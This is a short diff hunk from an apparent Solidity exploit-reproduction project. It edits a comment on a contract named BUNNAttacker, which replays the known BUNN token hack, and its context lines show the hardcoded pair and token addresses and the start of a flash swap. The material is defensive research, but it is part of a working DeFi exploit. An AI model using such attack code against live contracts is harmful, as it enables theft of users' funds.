@@ -39,7 +39,7 @@ IBUNN constant BUNN = IBUNN(0xc54AAecF5fA1b6c007d019a9d14dFb4a77CC3039);
 IPair constant PAIR = IPair(0xb4B84375Ae9bb94d19F416D3db553827Be349520);
 
 /// The DeFiHackLabs attack from test/BUNN_exp.sol, moved into its own contract
-/// so it can run against both versions. pancakeCall is copied verbatim.
+/// so it can run against both versions. pancakeCall makes the same deliver(990e9) call (logging omitted).
 contract BUNNAttacker {
     function run() external {
         PAIR.swap(44 ether, 1_000_000_000_000, address(this), "0x0");
